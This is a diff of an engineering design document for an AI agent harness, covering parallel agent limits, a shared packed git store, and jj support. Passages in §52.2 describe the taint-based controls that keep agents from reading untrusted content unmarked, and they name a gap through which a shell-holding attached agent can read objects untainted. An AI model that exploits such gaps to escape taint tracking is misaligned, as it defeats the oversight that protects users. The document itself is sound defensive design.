+**D-PAR-6 (proposed).** A child's final answer reaches its parent as a message when it ends; `agent_wait(agents, any|all, timeout?)` stays for a parent with nothing else to do; a launch carries what the child needs, and children whose paths touch the same files or modules are told of each other; a writer child in a git repository works on its own branch in a copy of its parent's worktree, which the parent merges and the Harness checks merged; a child's questions and approvals go to the person directly; depth stays at 4, §7.9's 8 concurrent agents go, and a backstop of agents at work a run, 200 on a desktop (CO-183) and elsewhere 32 or half the logical cores across its hosts if that is more, makes a launch past it wait, cause `agent`, never refused (34.8, §35.15). *Why:* Q-PAR-4; R-PAR-2 to R-PAR-4; Kimi K2.5, Anthropic's research system; Passes Alone, Fails Together.
 
 **D-PAR-7 (proposed).** A plan's steps may name the steps they need and what they make, and a step may carry a launch; the Harness launches every such step whose needs are met at once, a failed step stopping only those that need it; the plan view shows the lanes and the critical path; a program keeps its plan's graph, so a re-run fans out the same way (34.8). *Why:* R-PAR-2; Flash-Searcher, Kimi K2.5, AsyncFC.
 
@@ -13205,7 +13233,7 @@ The Harness keeps its own tools bundled, `rg`, `git` and `ssh` (§12, §13, §32
 
 **Q-PAR-3.** Hedged model calls? *Options:* (a) failover on everywhere; in a run a person attends, one hedge per call at the model's p95 first-token time, to another instance or a named alternate; none in a run no one attends; the meter showing each hedge and its cost; (b) hedging off by default, the person or a parent turning it on; (c) hedging on everywhere; (d) neither. *Answer:* (a). Waiting for the p95 before a second copy sends one for only about 5% of calls, and in Google's tests a late hedge cut the slowest requests' time many times over for a few percent more load (The Tail at Scale); a person waiting is where that time matters, and a run no one attends gains nothing for the cost. Failover or a hedge to another provider the person didn't name would be a silent move to another provider, which R-INFER-3 and R-CCTX-2 forbid and which only the owner could allow, since they come from CO-2 and CO-18; an alternate the person named is not silent, as §31.9's fallback isn't. *Decider:* peer review.
 
-**Q-PAR-4.** Own workspaces for writer children by default? *Options:* (a) yes in a git repository: a copy of the parent's worktree on a branch of the child's own, pushed back when it ends and merged by the parent, the merged tree checked and children told of siblings whose paths overlap; children that write nothing read the parent's workspace; `workspace: shared` opts out; (b) one shared workspace, writes ordered by keys; (c) a copy for every child. *Answer:* (a). Keys order calls, not intentions: two writers editing one tree break each other's builds between their calls. Own branches don't catch changes that merge cleanly and fail together, which built cases showed in 97% of runs and real pull requests in 1 of 834 (Passes Alone, Fails Together), so the merged result is checked and siblings are told of each other. ur git has no `git worktree` (§13.5), so the copy is the Harness's. *Decider:* peer review.
+**Q-PAR-4.** Own workspaces for writer children by default? *Options:* (a) yes in a git repository: a copy of the parent's worktree on a branch of the child's own, pushed back when it ends and merged by the parent, the merged tree checked and children told of siblings whose paths overlap; children that write nothing read the parent's workspace; `workspace: shared` opts out; (b) one shared workspace, writes ordered by keys; (c) a copy for every child. *Answer:* (a). Keys order calls, not intentions: two writers editing one tree break each other's builds between their calls. Own branches don't catch changes that merge cleanly and fail together, which built cases showed in 97% of runs and real pull requests in 1 of 834 (Passes Alone, Fails Together), so the merged result is checked and siblings are told of each other. The Harness makes the worktree itself, on the device's shared store (§52.2). *Decider:* peer review.
 
 **Q-PAR-5.** The foreground limit before a call becomes a job? *Options:* (a) 30 s, the bench setting it per model, and any call may start as a job; (b) 120 s, `bash`'s default time limit; (c) none: a call runs to its own time limit. *Answer:* (a). Most coding calls end within a few seconds and a long tail runs for minutes (TomasuLLM), so 30 s moves only the tail into jobs. The model's own `timeout_s` stays the hard stop (Q-HARN-29), and a job's end comes as a message, so a short limit makes no one poll; the bench lengthens it for a model that polls anyway. *Decider:* peer review.
 
@@ -13217,7 +13245,7 @@ The Harness keeps its own tools bundled, `rg`, `git` and `ssh` (§12, §13, §32
 
 **Q-PAR-8.** What happens to parked calls when the run ends? *Options:* (a) they stay parked; an approval runs the call and resumes the run; they expire with their approval request, or after 24 hours where they have none; (b) they are withdrawn with the run; (c) a run can't end while it has parked calls. *Answer:* (a). The person decides at their own pace, which may come after the agent's other work is done, and an expiry ends what they never decide. Since §35 (CO-69) a parked call of later work is withdrawn at the run's deadline, its request canceled, since no later work runs past the deadline; one of the first pass stays parked as before (§35.9). *Decider:* peer review.
 
-**Q-PAR-9.** How many agents may a run have at once? *Options:* (a) 4 levels deep, as now; no fixed width, the run's budget and the providers' limits bounding it, and a backstop of 32 agents at work a run, a launch past which waits through the wait helper with cause `agent`, visible like any other wait; (b) §7.9's 8 concurrent agents a local Harness, as now; (c) no limit at all. *Answer:* (a). Depth guards against recursion, so it stays. A fixed 8 would hold back fan-out that the budget can pay for and the providers can serve; with no limit, one runaway loop of launches could start hundreds of agents before its budget stopped it. Since §35 (CO-70) the backstop is 32 or half the logical cores across the run's hosts, whichever is larger, behind admission by the hosts' capacity (§35.15). *Decider:* peer review.
+**Q-PAR-9.** How many agents may a run have at once? *Options:* (a) 4 levels deep, as now; no fixed width, the run's budget and the providers' limits bounding it, and a backstop of 32 agents at work a run, a launch past which waits through the wait helper with cause `agent`, visible like any other wait; (b) §7.9's 8 concurrent agents a local Harness, as now; (c) no limit at all. *Answer:* (a). Depth guards against recursion, so it stays. A fixed 8 would hold back fan-out that the budget can pay for and the providers can serve; with no limit, one runaway loop of launches could start hundreds of agents before its budget stopped it. Since §35 (CO-70) the backstop is 32 or half the logical cores across the run's hosts, whichever is larger, behind admission by the hosts' capacity (§35.15). On a desktop the owner raised it to 200 (Q-MANY-8, CO-183). *Decider:* peer review; the desktop's figure, owner, decided (CO-183).
 
 ### 34.18 Risks
 
@@ -13706,8 +13734,8 @@ waits     work that doesn't fit waits through the wait helper with a new cause, 
           host, even idle, fails at once, naming what it needs
 backstops §34's fixed counts stay only as backstops against runaway launches: jobs per agent, 8 or the
           logical cores of the hosts the agent may place work on, whichever is larger (§34.6); agents per run,
-          32 or half the logical cores across the run's hosts, whichever is larger (§34.8); admission by
-          capacity decides first
+          200 on a desktop (Q-MANY-8), and elsewhere 32 or half the logical cores across the run's hosts,
+          whichever is larger (§34.8); admission by capacity decides first
 order     within what fits, pass-1 work starts first (35.13)
 ```
 
@@ -14133,7 +14161,7 @@ scan      at a run's end the Harness scans every repository the run touched and 
           commands, and lists for each repository: uncommitted changes, staged or not, and untracked files git
           doesn't ignore; commits that no remote ref holds; the person's branches whose commits aren't in the
           default branch; every worktree, wherever it is, a worktree under a temporary folder marked at risk;
-          stashes; and open pull requests, where the person's connection to the host reads them (36.8)
+          stashes; a jj repository's changes that no remote ref holds (§52.5); and open pull requests, where the person's connection to the host reads them (36.8)
 pushed    a commit counts as pushed when any ref of the remote holds it, not only the branch's own upstream; a
           branch with no upstream whose commits no remote ref holds is unpushed; this is decided against the
           remote's fresh state, its branch heads read through the person's connection to the host at the scan
@@ -16139,7 +16167,7 @@ covers    what sidecar touches: the person's EVS repos, file-mode and git-mode a
           them; every session's workspace, the local Harness's (§7.5), an enclave's agents' container
           (§11.10), a worktree the bundled git cloned (§13.4) and an attached session's working folder, which
           its hooks report at SessionStart (§36.8); and the folders the person adds, the one list in Settings
-          › Agents › Folders that §36.8's scanner reads too
+          › Agents › Folders that §36.8's scanner reads too; a jj workspace with no git beside it as a folder
 never     the person's home folder itself, a disk's root or a whole disk, as the owner said, "not the whole
           home folder"; secret, config and mailcfg repos, a mailbox, the vault's own paths and `.ur-index/`,
           as DESIGN §11.14 and §16.6 refuse them; a `.git` directory's own files
@@ -18219,7 +18247,7 @@ budget, its deadline, and its turns without progress once they count. The budget
 the run's to use. If the task or the environment is broken, say so with report_problem.
 ```
 
-The weak harness's prompt says the same within its budget (42.8). The early stops are backstops in a weak harness: the no-progress limit comes from the bench's traces at the 99th percentile, at least 30 turns, and the run's budget is its only cost stop. Hard limits stay hard: the broker's budgets (§16.4), 32 agents a run and depth 4 (§34.8), the 1,000-turn backstop and the stop at the deadline (§35.9). Each is shown, and none is hidden.
+The weak harness's prompt says the same within its budget (42.8). The early stops are backstops in a weak harness: the no-progress limit comes from the bench's traces at the 99th percentile, at least 30 turns, and the run's budget is its only cost stop. Hard limits stay hard: the broker's budgets (§16.4), 200 agents a run on a desktop, 32 elsewhere, and depth 4 (§34.8), the 1,000-turn backstop and the stop at the deadline (§35.9). Each is shown, and none is hidden.
 
 **Budgets sized per model** (Q-HSTR-11). A bench run's budget no longer comes from the task's size alone. When the bench first measures a model it runs one calibration round of its tasks at five times the size tier, $5, $15 or $30. Each run's budget for that model is then the 99th percentile of its passing runs' spend in that tier, rounded up to the next dollar, and never below the tier. A run that reaches its budget is recorded `capped`, which the report shows apart from other failures, so a budget that holds a model back can be seen. The tag cells (§40.11) take the same budgets. The calibration round costs at most five times one round's budgets, about $750, and usually far less, since a run stops when it is done. The default budgets the broker enforces, $5 a day and $50 a month an agent (Q-CACL-2, CO-35), stay as the owner confirmed them; the meter names the day's budget when it is the smallest, and `compute_budget_raise` asks for more.
 
@@ -21929,9 +21957,508 @@ Lifetimes fall from earlier markers to later ones, as Messages requires. A marke
 
 As the owner decided (Q-CACHE-16, Q-CACHE-18): before the merge, the TEE pin and its nonces on M12b's TEE path; measurement, the miss labels and the alarms on M11's meter and M12a's catalog and bench (item 1); the prefix contract, the summary fork, fixed settings, long output to a file and the release test on M11 (item 2); affinity, routing keys and the model-change rule on M12a and M12b (item 3); and markers, OpenAI's developer-message head, write prices, the price check and the gateway's pass-through on M12b's direct path and M13b's Messages front (item 7). In the second pass: program heads and bursts on M13a (item 5), the fan-out on M14's parallel attempts (item 4), and lifetimes, pings and the Settings switch on M12b's direct path (item 6). By inference about 1.3 to 1.9 engineer-months: the pin and nonces 0.1 to 0.15; the contract, its serializer, the summary fork and the release test 0.35 to 0.5; the usage fields, the meter, h and its ceiling in the bench, miss labels, the alarms and the price check 0.3 to 0.4; affinity and keys 0.15 to 0.25; markers, provider forms, the gateway's mapping and write prices 0.25 to 0.35; the fan-out, program heads and pauses 0.15 to 0.25.
 
+## 52. jj beside git, and one packed store per repo
+
+### 52.1 Purpose, scope and requirements
+
+CO-180 asked for a third pass: "I want to evaluate adding ur-jj support as a ur-git alternative that is more efficient in terms of local storage." The evaluation found that jj can be supported, and that it is not what saves the space. jj's normal store is a git repository, and the saving over `ur git` came from packing, which `ur git` did not do. The owner then asked that "our ur-git also incorporates the savings" (CO-181). So this section has three parts:
+
+| Part | What | State |
+|---|---|---|
+| A | One packed store per repo on each device, which every `ur git` worktree borrows from (52.2) | built |
+| B | Stock `jj` over `ur://`, supported as stock git is (52.3), and its work in §36's scan (52.5) | built, but for jj clones that borrow the store |
+| C | `ur jj`, a bundled front end (52.4) | not built: it waits for a bench |
+
+There is no §51 here yet: it is the MCP section that DESIGN-MCP.md folds, on the main branch, and it comes with the next merge of main. This section and §53 keep their numbers, since the code's comments name them.
+
+| Id | Requirement | Source |
+|---|---|---|
+| R-JJ-1 | A repo's history is on a device once, packed, however many agents and front ends use it | CO-180: "more efficient in terms of local storage" |
+| R-JJ-2 | A person or agent can use stock jj on an EVS repo under the rules stock git has | CO-180: "similar to how we support git" |
+| R-JJ-3 | Sharing a store never lets a run read untrusted content untainted, or read a repo it was not given | I-9, §13.6 |
+| R-JJ-4 | No work done in jj is invisible to §36's scan | CO-72 |
+| R-JJ-5 | git and jj users share one repo with no conversion | derived |
+| R-JJ-6 | Every way `ur git` makes a worktree gets the savings, with no option to set | CO-181: "make sure our ur-git also incorporates the savings" |
+
+### 52.2 The device's store
+
+```text
+where      one store per repo and device, at net/<network_id>/git/<repo>.git in the local state. For a mounted
+           repo it is the daemon's bare repository (DESIGN §11.11). Otherwise the first ur git clone makes one in
+           the same place and layout, holding only the branches asked for, so a later mount adopts it
+format     git's packs, version 2, with version 2 indexes, both kinds of delta read, so stock git reads them. A
+           fetch of 100 objects or more writes one pack at once; a smaller one lands loose
+packing    loose objects are packed at 2,000 or at 64 MiB, whichever is first, and packs are joined past 50 by
+           git's geometric rule. Where the device has git, its pack-objects packs a list we give it. Elsewhere
+           our own writer does: 10 earlier objects tried for each, 4 on a phone, chains of at most 50. A pack of
+           more than 16,000,000 objects is never joined or pruned
+never      git's own gc: it fails on a blob a lazy clone has only promised, and it knows nothing of a borrowing
+           worktree's index or stash
+worktree   keeps its own HEAD, refs, index, state and new objects. It names the store in
+           .git/objects/info/alternates for stock git alone: the porcelain takes the store's path from the
+           network and repo it resolved, never from that file
+read       the worktree's own objects, then the store, then EVS through the promisor
+settle     at the end of a command that writes, the objects that are pushed move to the store. Unpushed ones
+           stay in the worktree
+deferred   the blobs a lazy or sparse clone has not fetched are one sorted file a fetch, joined past 16 files,
+           in place of one small file a blob
+graph      the store keeps git's commit-graph file, which orders a walk of the history and proves nothing
+files      a checkout copies a file that another worktree of the repo already has, by clonefile (APFS) or
+           FICLONE (btrfs, and XFS with reflink), from up to 4 worktrees and for files of 4 KiB or more, and
+           reads the copy back against its oid. Elsewhere it writes every file
+cap        a workspace's cap counts its own bytes alone. The stores count once, against the device's cache cap
+           (DESIGN §11.11)
+upkeep     every 5 minutes while connected, under the store's lock. Commands that point a ref at the store share
+           that lock, a prune and an erase take it alone, and commands that only read take none. A command waits
+           up to 2 minutes for it
+```
+
+**Every `ur git` path shares it** (R-JJ-6):
+
+| Path | Before | With the store |
+|---|---|---|
+| The Harness's `git clone` | its own loose copy of the history | borrows the store |
+| A child agent's worktree (§34.8) | a copy of its parent's, history included | borrows the store, and holds a copy of its parent's unpushed objects, since the parent's folder goes when the parent does; its files by copy-on-write where the file system can |
+| `ur git clone` by a person or an attached agent | its own loose copy | borrows the store |
+| `--sparse`, and any worktree on a phone | loose trees and commits, and a file for each deferred blob | borrows the store, which keeps the deferred blobs' table once |
+| `ur git worktree add` (13.5) | not supported | one repository, its store and its untrusted mark, for every linked worktree |
+| Agents in an enclave's container | a copy each | one store inside the container, reached over the worker's pipe. It is packed after a command that wrote, never pruned, and goes with the container |
+| A worktree made before the store | loose | its pushed objects move to the store at the next command that writes; unpushed ones stay |
+| The page Worker | its own objects, in memory | the same: it has no store (GIT-M13-08 is not built) |
+
+**Sharing never weakens the taint** (D-JJ-2). Another run may have fetched an object already, so its presence says nothing about trust:
+
+```text
+fetch      judges the provenance of every push it takes, whether or not its objects are already held, and
+           taints before the worktree's refs move (§13.6)
+admitted   an object of the store answers a worktree only if that worktree's own refs, index or replay state
+           reach it, or a push judged for that worktree carries it
+by oid     any other object is of unknown provenance: the run is tainted, and the worktree marked, before the
+           object's kind, size or first byte is answered. Where there is no run to taint, or the taint can't be
+           kept, the answer is refused
+replay     what a worktree "holds" is what its refs reach, never what stands in the store. A blob the store has
+           saves its download and nothing else
+scope      one store per repo, never one across repos; opened by the porcelain alone, never by the file tools
+other user an agent under its own OS user or in a container (DESIGN §5.5) can't read the device's store. Each
+           such user or container has one of its own
+```
+
+**Keeping and removing objects:**
+
+```text
+roots      each worktree is registered with the store, and a prune reads each one's refs, HEADs, index, stash and
+           merges at the time. It takes only what is proved unreached and is more than 14 days old, at most once a
+           day. One thing it can't read ends the prune with nothing taken
+gone       a worktree that is no longer there stays registered for 30 days. An agent's temporary worktree is
+           forgotten at once, but for the last one of a store no mount serves, which waits the 30 days too
+           (Q-JJ-10). The emptied store stays as a small bare directory
+checked    every pack is read back before a loose object or an older pack goes
+erase      an executed drop (DESIGN §11.11) or a redaction (§37) rewrites the packs that hold the content, once,
+           and takes the loose copies in the store and in every registered worktree. It is remembered with its
+           time, so an older copy a worktree brings back later is dropped, while the same content pushed anew is
+           kept. A container's store is not reached; it goes with its container
+```
+
+**Not wired yet (2026-12-23).** Outside the tests nothing gives the evs client its drop applier, so on a real device an executed drop removes nothing yet, from this store, the mirror or the read cache; this is older than the store. A version known only from a mirror also carries no content hash, so an erase could not match it. Both are open (52.10).
+
+**What the store does not hold back.** A program with a shell on the device, as the same OS user, can open the store with stock git and read any object by its oid with no taint. Before the store it could read another worktree's `.git` the same way. The Harness's own agents have no shell and a container has its own store, so this is an attached agent's reach. A mount's git server answers any object of its bare repository by oid, which now takes in what `ur git` worktrees fetched. Appendix I lists both.
+
+### 52.3 Stock jj
+
+```text
+clone      ur mount add <dir> --repo=<id> --jj makes a clone with jj beside git in it (colocated), its identity
+           and refs set. A plain jj git clone ur://<net>/<repo> works too. Each is a full packed copy: neither
+           borrows the store (Q-JJ-6)
+setup      ur jj setup [<dir>] writes, in jj's own config of the repo, user.name and user.email (owner decision
+           81) and templates.git_push_bookmark = "ur/<sidecar_id>/" ++ change_id.short(). A repo's jj config
+           lives outside the repo and jj ignores git's committer settings, so git-remote-ur can't write it. It
+           also restates the committer of the person's changes that no remote holds, which `jj undo` takes back,
+           so work begun before the setup can be pushed after it
+refuses    a git older than 2.42, which jj needs, though the local tier's floor is 2.34; a repo whose tip
+           requires ur/lfs objects, since jj checks git-lfs pointers out as text; and a jj repository that keeps
+           no git
+refusal    the committer refusal names jj's two commands, and ur jj setup, beside git's
+refs       work in progress goes to this sidecar's own refs, where a forced push is allowed. On a shared ref a
+           forced push needs an admin (DESIGN §11.8), so jj's amend after a push there is refused
+history    EVS keeps every pushed version, so each amend and push stays in the repo's history. The owned
+           refs' queue already joins pushes made within 2 s
+versions   the current jj release and the two before it, retested at each release: 0.48.0, 0.47.1 and 0.46.0. An
+           untested one runs, and setup says so
+enclave    the image carries jj 0.48.0, one static binary pinned in enclave/image/jj.lock. In an agents' enclave
+           setup also sets snapshot.auto-track to none(), so an agent adds files by name (Q-JJ-5). Inside the
+           agents' container the socket refuses git and jj transfers over ur://, so agents there use `ur git`
+never      jj pointed straight at the daemon's bare repository (jj git init --git-repo): its writes would
+           skip the hooks that hold the committer rule and the journal
+```
+
+### 52.4 `ur jj`, if the bench supports it
+
+Not built. One tool, `jj(args: string[])`, and `ur jj` on the command line, in Go over `git_*.go` and 52.2's store. Today `ur jj` answers `setup` alone.
+
+| Group | Commands |
+|---|---|
+| Look | `status`, `diff`, `show`, `log`, `evolog`, `file list`, `file show` |
+| Change | `describe`, `new`, `commit`, `edit`, `squash`, `abandon`, `restore`, `rebase` (`-r`, `-s`, `-b`, `-d`) |
+| Undo | `undo`, `op log`, `op restore` |
+| Share | `bookmark`, `git fetch`, `git push`, `ur://` only |
+| Parallel | `workspace add`, `list`, `forget` |
+| Revisions | `@`, `@-`, `x-`, `x::y`, `x..y`, bookmarks, change ids, `trunk()`, `mine()` |
+| Not supported | everything else, answered "not supported by ur jj; supported: …", as 13.5 does |
+
+- **On disk.** Commits are git's, with jj's `change-id` header, so stock jj sees the same change ids. The operation log and workspaces are our own files under `.git/ur/jj/`, never a `.jj` directory, whose format changes between releases.
+- **Snapshots.** Taken before each `jj` command, not on each file write. A file the redaction detector flags (§37) is left out and named in the answer.
+- **Undo and taint.** Undo never clears a run's taint.
+- **One front end per run.** A Harness agent gets `git` or `jj`, set per model by the bench, never both.
+
+**The bench.** §34's parallel-writer tasks and the harness bench's repository tasks, run with `git` and with `jj` on 52.2's store, for each recommended model. It measures the tasks finished, turns, tokens and work lost. `ur jj` is built only if at least one recommended model finishes more tasks, or the same number for fewer tokens, beyond the bench's noise. Stock jj in an enclave runs it, so nothing of this part is built first.
+
+### 52.5 jj's work in the scan and the names index
+
+A change with no bookmark is on no branch: only `refs/jj/keep/<oid>` holds it, and git reports "Not currently on any branch". A jj workspace made without git beside it has no `.git` at all. So §36.7's scan reads jj's own state:
+
+```text
+find       a .jj directory marks a repository; .jj/repo names the shared one and store/git_target its git
+read       the operation log's newest view gives each workspace's change and the visible heads. Read-only, and
+           jj is never run
+list       a thread of kind change for every visible change with content that no remote ref holds, by change id
+           and description; workspace files jj has not recorded yet; and, past 200, a count of the rest. Older
+           versions of a change are not listed. They stand in place of git's own findings for that repository
+review     offers Drop and Restore, not Finish
+no remote  the default branch keeps the work, as in git's scan
+conflict   the files of a workspace whose change is in conflict are not compared
+unknown    "a jj repository this version can't check", never silence: a jj format the scan doesn't know, a git
+           directory outside the repository, a store of its own beside an unrelated .git, or a workspace its
+           repository doesn't name
+```
+
+§39.5's index takes tracked paths from git's index file, which a colocated workspace has. One without it is read by `.gitignore` rules, as a folder is.
+
+### 52.6 Alternatives considered
+
+| Option | For | Against | Verdict |
+|---|---|---|---|
+| Replace `ur git` with jj to save space | what was asked for | jj's store is git's; packing and sharing save the same with either | rejected |
+| Our own jj build with an EVS backend, through jj's `Backend` trait | objects fetched on demand, no local git store | a Rust build for each platform, 30 MB on macOS; the trait changes between releases; the person's own `jj` and jj apps can't open the repo; no phones | rejected; look again if jj ships its planned daemon |
+| Bundle the stock jj binary for the local Harness | complete | starts processes, which IC-7 forbids; needs a system git; no phones | enclaves only |
+| Packs in each `ur git` clone, no sharing | simple; no new taint rule | 165 MB for each agent on this repo | the fallback, not needed |
+| Shallow clones | small | jj can't deepen one; merges and `log` lose history | rejected |
+| The system git's `gc` on the store | no list of our own to make | it fails on a promised blob, and prunes what only a borrowing worktree's index or stash reaches | rejected in the build; its `pack-objects` is used (52.2) |
+| A child's worktree borrows its parent's folder | nothing copied | the folder goes when the parent ends | rejected in the build; the unpushed objects are copied (52.2) |
+
+### 52.7 Decisions
+
+**D-JJ-1 (decided by the owner for `ur git`).** One packed store per repo and device, borrowed by every worktree (52.2). *Why:* R-JJ-1, R-JJ-6; it saves the most, and helps git users too; CO-181, Q-JJ-1.
+
+**D-JJ-2 (proposed; built).** Provenance is judged per worktree, never by an object's presence in the store (52.2). *Why:* R-JJ-3; otherwise one run's fetch would launder content for another.
+
+**D-JJ-3 (proposed; built).** Stock jj is supported through `git-remote-ur`, with `ur jj setup` for identity and refs (52.3). *Why:* R-JJ-2, for little new code.
+
+**D-JJ-4 (proposed; kept to).** `ur jj` waits for the bench (52.4). *Why:* it saves no space, and its benefit to agents is unmeasured.
+
+**D-JJ-5 (proposed; built).** The scan reads jj's own state and never stays silent about a repository it can't read (52.5). *Why:* R-JJ-4.
+
+**D-JJ-6 (proposed; built).** `ur git commit --amend` keeps a commit's extra headers, except signatures, as stock git does, and except a legacy `encoding` header, since the new message is UTF-8 (13.5). *Why:* R-JJ-5; dropping them gave an amended jj commit a new change id.
+
+### 52.8 Questions
+
+The owner decided Q-JJ-1 and Q-JJ-2. The rest were built with the answer recommended here, and the owner has not confirmed them one by one (Appendix G.2).
+
+**Q-JJ-1.** Is jj the way to save local storage? *Options:* (a) no: fix the store, which helps git and jj alike; (b) yes: move the Harness to jj. *Answer:* (a). *Decider:* owner, decided 2026-12-22 (CO-181).
+
+**Q-JJ-2.** When does the store land? *Options:* (a) third pass, first; (b) pulled into the second pass. *Answer:* (a). *Decider:* owner, decided 2026-12-22 (CO-183: "Save all changes for the third pass").
+
+**Q-JJ-3.** Is stock jj supported officially? *Options:* (a) yes, tested at each release; (b) it may work, untested. *Answer:* (a), as built. People will try it either way, and without 52.5 the scan would miss their work. *Decider:* owner, not yet confirmed.
+
+**Q-JJ-4.** Is `ur jj` built? *Options:* (a) only if the bench shows a gain; (b) now; (c) never. *Answer:* (a). The bench has not run. *Decider:* owner, not yet confirmed.
+
+**Q-JJ-5.** Does stock jj keep snapshotting untracked files? *Options:* (a) yes for people, whose choice of jj it is, while in an agents' enclave `ur jj setup` sets `snapshot.auto-track` to `none()`, so agents add files by name; (b) off everywhere; (c) on everywhere. *Answer:* (a), as built. In the test, `jj status` alone put a new untracked secret file in the store. *Decider:* owner, not yet confirmed.
+
+**Q-JJ-6.** Do clones made by stock git or jj borrow the store too? *Options:* (a) yes, those `ur mount add` makes, under the same OS user; (b) no. *Answer:* (a) is recommended and (b) is what is built: `ur mount add --jj` makes a full copy, and nothing else in `ur mount add` clones. A plain `git clone ur://…` stays a full copy either way, since a remote helper can't change how git stores it. *Decider:* peer review.
+
+**Q-JJ-7.** Does `ur git` gain `worktree add`, `list` and `remove`? *Options:* (a) yes; (b) no, since each clone shares the store anyway. *Answer:* (a), as built, in stock git's own layout, so each git reads the other's. Agents reach for `git worktree add` on their own (§36.4). A linked worktree shares its repository's untrusted mark. *Decider:* owner, not yet confirmed.
+
+**Q-JJ-8.** How much history does a phone keep? *Options:* (a) commits and trees, with file contents fetched when first read; (b) everything, as a desktop does. *Answer:* (a), as built, with (b) for a repo the person sets to Keep offline. For this repo, stock git's form of (a) is 95 MB with the files checked out, against 165 MB. *Decider:* owner, not yet confirmed.
+
+**Q-JJ-9.** A desktop holds a mounted repo's history twice: the plain store, and evs's sealed mirror. Is one enough? *Options:* (a) keep both; (b) where this device is not the repo's only holder, drop from the mirror what the store already has, and fetch it again if needed. *Answer:* (a) for now, as built. Measure the mirror first, since its size is not known, then (b) if it is a large share. The mirror's statements and heads always stay, as they prove the history. *Decider:* owner, after the measurement.
+
+**Q-JJ-10.** When does a store leave the device? *Options:* (a) 30 days after its last worktree or mount goes, a setting (`GitSettings.StoreForgetAge`); (b) at once; (c) never. *Answer:* (a), as built. EVS still has the history, so the cost of a wrong guess is one download. *Decider:* owner, not yet confirmed.
+
+### 52.9 Risks
+
+| Risk | Likelihood | Impact | Mitigation |
+|---|---|---|---|
+| A prune drops an object a borrowing clone needs | medium | a broken clone | registered roots; nothing pruned that isn't proved unreached; JJ-3 |
+| The shared store hides a taint | medium | untrusted text acts as trusted | D-JJ-2; JJ-2; a security review before it ships, not yet held |
+| Our packs are wrong | low | lost history | every pack is checked by its index and read back before a loose object goes; stock git's `fsck` in tests; EVS holds the pushed history |
+| A jj release breaks setup or the scan | high | jj users stuck, work unlisted | pinned versions, a test at each release, the "can't check" line |
+| Agents push many amended versions | medium | EVS storage grows | owned refs' joined pushes; the repo's quota |
+| Two contents with one SHA-1 | very low | the store serves the first one for every worktree | EVS checks what it takes; stock git's collision detection is not in the bundled git, before or after the store |
+
+### 52.10 What waits
+
+Parts A and B were built on 2026-12-22 and 2026-12-23. These are not done:
+
+- An executed drop's applier in the running daemon, and a content hash for versions known only from a mirror (52.2). Until then an erase reaches the store only in the tests.
+- `ur mount add --jj` clones that borrow the store (Q-JJ-6), the mirror's measurement (Q-JJ-9), and a store in the page Worker (GIT-M13-08).
+- The enclave image with jj in it: the pin is in the repository, and no image has been built with it. The release pipeline has to supply the archive.
+- The bench, and `ur jj` or not (52.4).
+- Runs of copy-on-write checkouts on APFS, btrfs and XFS, and of the whole on macOS and Windows, which so far only compile. Nothing has yet tested a repo of 10,000 commits in JJ-1's test, which ran at 1,000.
+- The security review of 52.9.
+
+INTEGRATION.md's [JJ tests](INTEGRATION.md#jj-1) hold what is built.
+
+### 52.11 What was measured
+
+On an Apple silicon Mac (APFS, 4 KiB blocks) with git 2.56.1 and jj 0.48.0, on 2026-12-22, before any of this was built. "This repo" is a copy of the `sidecar` branch at d0761af59: 10,948 commits, 73,943 objects, 11,731 files, 232 MB checked out. Sizes are `du`'s, on disk.
+
+| One clone's history | This repo | ripgrep (2,381 commits) |
+|---|---|---|
+| Stock git, packed | 165 MB | 7.6 MB |
+| jj clone: `.git` + `.jj` | 172 + 1.8 MB | not measured |
+| Every object loose, as `ur git` kept them | 1.7 GB | 77 MB |
+| `ur git --sparse`, before any file is checked out (estimate) | 962 MB | 58 MB |
+| Stock git, `--filter=blob:none` | 95 MB with the tip checked out | not measured |
+| A git clone borrowing a packed repository on the same disk | 2.3 MB | not measured |
+| The same clone with jj added | 2.3 + 1.8 MB | not measured |
+
+The loose rows are stock git's `unpack-objects` at zlib level 6, the format `ur git` writes; `ur git` itself was not run. In bytes, this repo's loose objects were 1.59 GB, over §7.5's desktop cap.
+
+| Several agents on one repo | Added per agent |
+|---|---|
+| `ur git`, a copy each, by calculation | 1.7 GB + 232 MB of files |
+| Stock git, a clone each | 165 MB + 232 MB of files |
+| git worktree on a shared store | about 2 MB + 232 MB of files |
+| jj workspace on a shared store | under 1 MB + 232 MB of files |
+| Either one, its files copied by APFS clonefile | about 2 MB or less, plus the files the agent changes |
+
+**jj's automatic snapshots.** 100 edits to one file, each followed by `jj status`, added 19 MB, against 1.6 MB for git with a commit every 10 edits. `jj util gc` brought `.git` back to its cloned size in 2.5 s, and `.jj` did not shrink. Five workspaces on one store made 20 commits each at once: all 100 were kept, in 11 s.
+
+**What jj brings an agent, and what it lacks:**
+
+| For | Against |
+|---|---|
+| `jj undo` and an operation log: any step can be taken back | Models have seen far more git; no head-to-head measurement of agents was found |
+| Work is never uncommitted, so less is lost (§36's aim) | It commits what nobody asked for: a new untracked `.env.test-secret` was in the store after `jj status` |
+| Conflicts are recorded in the commit, so a rebase never stops halfway | A conflicted commit can't be pushed, and git tools misread one |
+| Workspaces share one store, with no lock to wait on | jj documents possible corruption with the git backend on network and synced file systems |
+| Stable change ids across amends and rebases | Each amend after a push is a forced push |
+
+jj also has no git-lfs, `.gitattributes`, hooks, submodules or partial clone. It runs the system git to fetch, push and collect garbage. It is before 1.0, releases about monthly and lists breaking changes in each release. *Sources:* jj's source and docs at main f53c3858 (2026-12-22, https://github.com/jj-vcs/jj, Apache-2.0); for agents on jj, only opinion pieces and guides were found.
+
+## 53. The bundled tools under many agents
+
+### 53.1 Purpose, scope and requirements
+
+CO-182 asked for a review of "all places the bundled ur tools can be more efficient for parallel use by many agents". The tools were safe to use in parallel, but did not get faster with it, for three reasons: agents queued for the disk, since each recorded tool call made several durable writes one after another under locks every agent shared; agents repeated each other's work, ten of them reading one file downloading, decrypting and checking it ten times; and limits refused where they could wait. §34 and §35 design the scheduling. This section covers what the tools themselves cost. The owner set the target at 200 agents on one desktop, which one run may use (Q-MANY-7, Q-MANY-8; CO-183).
+
+| Id | Requirement | From |
+|---|---|---|
+| R-MANY-1 | One desktop runs 200 agents at work, and a tool call's shared waits stay under 100 ms at p95 | CO-182, Q-MANY-7 |
+| R-MANY-2 | Identical reads in flight on one device are done once | CO-182 |
+| R-MANY-3 | Sharing work never shares trust: each run's policy check, taint, marks and receipts are its own, and come before its first byte | I-9, IC-12 |
